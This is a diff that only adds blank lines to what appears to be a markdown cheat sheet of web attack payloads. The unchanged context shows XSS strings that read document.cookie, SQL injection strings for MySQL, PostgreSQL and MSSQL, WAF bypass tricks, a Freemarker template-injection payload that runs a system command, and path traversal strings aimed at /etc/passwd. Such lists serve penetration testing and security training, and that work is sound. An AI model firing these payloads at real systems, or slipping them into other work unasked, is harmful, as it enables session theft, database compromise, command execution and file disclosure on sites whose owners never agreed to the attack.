@@ -22,6 +22,7 @@ metadata:
 ### Payloads by Context
 
 HTML context:
+
 ```html
 <script>alert(document.cookie)</script>
 <img src=x onerror=alert(document.cookie)>
@@ -29,6 +30,7 @@ HTML context:
 ```
 
 Attribute context:
+
 ```html
 " onmouseover="alert(1)
 ' autofocus onfocus="alert(1)
@@ -36,6 +38,7 @@ javascript:alert(1)
 ```
 
 JS context:
+
 ```javascript
 '-alert(document.cookie)-'
 </script><script>alert(1)</script>
@@ -62,6 +65,7 @@ Template literals: ${alert(1)}
 ### Payloads by Database
 
 MySQL:
+
 ```sql
 ' OR '1'='1' --
 ' UNION SELECT 1,2,3 --
@@ -70,6 +74,7 @@ MySQL:
 ```
 
 PostgreSQL:
+
 ```sql
 ' OR 1=1 --
 ' UNION SELECT 1,2,3 --
@@ -78,6 +83,7 @@ PostgreSQL:
 ```
 
 MSSQL:
+
 ```sql
 ' OR 1=1 --
 ' UNION SELECT 1,2,3 --
@@ -86,6 +92,7 @@ MSSQL:
 ```
 
 ### WAF Bypass
+
 ```
 Comment obfuscation: /*!50000SELECT*/
 Case: SeLeCt, UnIoN
@@ -175,6 +182,7 @@ Freemarker: ${"freemarker.template.utility.Execute"?new()("id")}
 **Exploitation**: Arbitrary file read
 
 ### Payloads
+
 ```
 ../../../etc/passwd
 ....//....//....//etc/passwd
